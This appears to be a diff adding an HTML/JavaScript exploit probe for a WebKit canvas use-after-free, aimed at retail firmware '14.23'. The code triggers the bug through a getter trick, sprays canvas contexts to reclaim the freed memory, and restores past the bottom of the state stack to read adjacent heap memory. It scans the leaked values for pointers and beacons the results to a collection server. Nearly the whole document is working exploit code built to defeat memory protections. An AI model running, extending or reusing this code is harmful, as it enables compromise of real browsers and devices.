@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>fw1423 f9: canvas UAF state-stack underflow (p635f-A port)</title>
+<style>body{font-family:monospace;font-size:11px;margin:8px;white-space:pre-wrap}</style>
+</head>
+<body>
+<pre id="out">f9: canvas UAF — state-stack desync + underflow read (p635f Phase A port; F9- beacons; CRASH_CLASS MODERATE)</pre>
+<script>
+'use strict';
+/*
+  f9-canvas-statestack.html — fw1423 family
+  Derived from: probes/phase13_webkit/adapted-guide-entry/p635f-canvas-uaf-statestack.html
+                Phase A (findings/ALL_PROBES.md ~L44072)
+  Purpose: CVE-2026-43720 info-leak escalation on retail 14.23 — round 6.
+  -- prior art: f8 showed pre-reclaim reads of the dangling context SEGV
+     (internal pointers dangle). This probe runs AFTER same-type reclaim:
+     the spray context REPAIRS the block, so getters are safe to call.
+  -- channel: GraphicsContextStateStack underflow. save() x3 via the alias
+     (shared stack), mutate via inner, restore() x3 via inner (saved values
+     should come back), then restore() PAST the stack bottom (depths 1-5).
+     Underflow pops adjacent heap memory AS a GraphicsContextState —
+     pointer-rich bytes surface as lineWidth/miterLimit/globalAlpha doubles.
+     isPointerLike scan per depth; per-depth beacons so a SEGV pinpoints it.
+  -- EXCLUDED: p635f Phase B's 100-deep-save channel (crashed old FW);
+     the 50-save deep-dump (kept conservative).
+  -- 14.23 facts: trigger = alpha-getter + BMR outer; reclaim = same-type
+     spray; fields bidi-aliased incl. shadow (f5-B).
+  -- beacons: F9-<tag>, image form (serve.py capture)
+*/
+var O = document.getElementById('out');
+function say(s) {
+  O.textContent += '\n' + s;
+  try { new Image().src = '/beacon/F9-' + encodeURIComponent(s.slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+}
+function bk(tag, d) { say('F9-' + tag + (d !== undefined ? '-' + String(d).slice(0, 800) : '')); }
+
+bk('START', navigator.userAgent);
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') + ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch(e) { return 'ERR'; }
+}
+
+function isPointerLike(v) {
+  if (typeof v !== 'number' || v !== v) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = v;
+  var hi = new Uint32Array(buf)[1];
+  return (hi >= 0xFFFF8000 && hi < 0xFFFFFFFF) || (hi >= 0x7F000000 && hi <= 0x7FFFFFFF)
+      || (hi >= 0x00007F00 && hi <= 0x00007FFF);
+}
+
+function triggerUAF() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 64; cv.height = 64;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function() { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch(e) {}
+  return {inner: inner, canvas: cv};
+}
+
+bk('A-START', 'state stack desync + underflow');
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('A-FAIL', 'no inner');
+} else {
+  var spray = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) spray.push(ctx);
+  }
+  var SENT = 5555.25;
+  try { uaf.inner.lineWidth = SENT; } catch(e) {}
+  var alias = -1;
+  for (var i = 0; i < spray.length; i++) {
+    if (spray[i].lineWidth === SENT) { alias = i; break; }
+  }
+  bk('A-ALIAS', alias >= 0 ? 'spray[' + alias + ']' : 'NONE');
+
+  if (alias >= 0) {
+    var af = spray[alias];
+
+    // Set known values
+    af.lineWidth = 100;
+    af.miterLimit = 200;
+    af.globalAlpha = 0.75;
+
+    // save() through alias — pushes current state onto the shared stack
+    af.save();
+    af.save();
+    af.save();
+    bk('A-SAVED', '3x through alias');
+
+    // Change values through inner
+    uaf.inner.lineWidth = 999;
+    uaf.inner.miterLimit = 888;
+
+    // restore() through inner — pops from the SAME stack
+    try {
+      uaf.inner.restore();
+      var r1 = {lw: uaf.inner.lineWidth, ml: uaf.inner.miterLimit, ga: uaf.inner.globalAlpha};
+      bk('A-R1', JSON.stringify(r1));
+    } catch(e) { bk('A-R1', 'ERR:' + e.message.slice(0,40)); }
+
+    try {
+      uaf.inner.restore();
+      var r2 = {lw: uaf.inner.lineWidth, ml: uaf.inner.miterLimit, ga: uaf.inner.globalAlpha};
+      bk('A-R2', JSON.stringify(r2));
+    } catch(e) { bk('A-R2', 'ERR:' + e.message.slice(0,40)); }
+
+    try {
+      uaf.inner.restore();
+      var r3 = {lw: uaf.inner.lineWidth, ml: uaf.inner.miterLimit, ga: uaf.inner.globalAlpha};
+      bk('A-R3', JSON.stringify(r3));
+    } catch(e) { bk('A-R3', 'ERR:' + e.message.slice(0,40)); }
+
+    // Underflow: restore() PAST the stack bottom, depths 1..5.
+    // Each pop past bottom reads adjacent heap as a state.
+    for (var depth = 1; depth <= 5; depth++) {
+      try {
+        uaf.inner.restore();
+        var rd = {lw: uaf.inner.lineWidth, ml: uaf.inner.miterLimit, ga: uaf.inner.globalAlpha,
+                  sb: uaf.inner.shadowBlur, ldo: uaf.inner.lineDashOffset};
+        var hex = ['lw=' + f64hex(rd.lw), 'ml=' + f64hex(rd.ml), 'ga=' + f64hex(rd.ga),
+                   'sb=' + f64hex(rd.sb), 'ldo=' + f64hex(rd.ldo)];
+        var ptrHits = [];
+        var names = ['lw','ml','ga','sb','ldo'];
+        for (var j = 0; j < names.length; j++) {
+          if (isPointerLike(rd[names[j]])) ptrHits.push(names[j] + '=' + f64hex(rd[names[j]]) + ' PTR!');
+        }
+        bk('A-UNDER' + depth, hex.join(' ') + (ptrHits.length > 0 ? ' | ' + ptrHits.join(' ') : ''));
+      } catch(e) {
+        bk('A-UNDER' + depth, 'ERR:' + e.message.slice(0,40));
+        break;
+      }
+    }
+
+    // Final transform hex dump (state may be corrupted by now)
+    try {
+      var txFinal = uaf.inner.getTransform();
+      bk('A-FINAL-TX', 'a=' + f64hex(txFinal.a) + ' b=' + f64hex(txFinal.b) +
+         ' e=' + f64hex(txFinal.e) + ' f=' + f64hex(txFinal.f));
+    } catch(e) { bk('A-FINAL-TX', 'ERR:' + e.message.slice(0,40)); }
+
+    // Same underflow but reading the TRANSFORM matrix (6 doubles per pop —
+    // more bytes of adjacent heap per depth)
+    bk('A-TX-START', 'transform underflow pass');
+    var uaf2 = triggerUAF();
+    if (!uaf2.inner) {
+      bk('A-TX-FAIL', 'no inner2');
+    } else {
+      var spray2 = [];
+      for (var i = 0; i < 200; i++) {
+        var c2 = document.createElement('canvas');
+        c2.width = 1; c2.height = 1;
+        var ctx2 = c2.getContext('2d');
+        if (ctx2) spray2.push(ctx2);
+      }
+      var SENT2 = 4444.75;
+      try { uaf2.inner.lineWidth = SENT2; } catch(e) {}
+      var alias2 = -1;
+      for (var i = 0; i < spray2.length; i++) {
+        if (spray2[i].lineWidth === SENT2) { alias2 = i; break; }
+      }
+      bk('A-TX-ALIAS', alias2 >= 0 ? 'spray[' + alias2 + ']' : 'NONE');
+      if (alias2 >= 0) {
+        var af2 = spray2[alias2];
+        af2.save(); af2.save(); af2.save();
+        uaf2.inner.setTransform(1, 2, 3, 4, 5, 6);  // mutate current state
+        for (var depth = 1; depth <= 5; depth++) {
+          try {
+            uaf2.inner.restore();
+            var t = uaf2.inner.getTransform();
+            var hx = ['a=' + f64hex(t.a), 'b=' + f64hex(t.b), 'c=' + f64hex(t.c),
+                      'd=' + f64hex(t.d), 'e=' + f64hex(t.e), 'f=' + f64hex(t.f)];
+            var ptrHits = [];
+            var tn = ['a','b','c','d','e','f'];
+            for (var j = 0; j < 6; j++) {
+              if (isPointerLike(t[tn[j]])) ptrHits.push('tx' + tn[j] + '=' + f64hex(t[tn[j]]) + ' PTR!');
+            }
+            bk('A-TX-UNDER' + depth, hx.join(' ') + (ptrHits.length > 0 ? ' | ' + ptrHits.join(' ') : ''));
+          } catch(e) {
+            bk('A-TX-UNDER' + depth, 'ERR:' + e.message.slice(0,40));
+            break;
+          }
+        }
+      }
+    }
+  }
+}
+bk('DONE', 'all phases complete');
+</script>
+</body>
+</html>
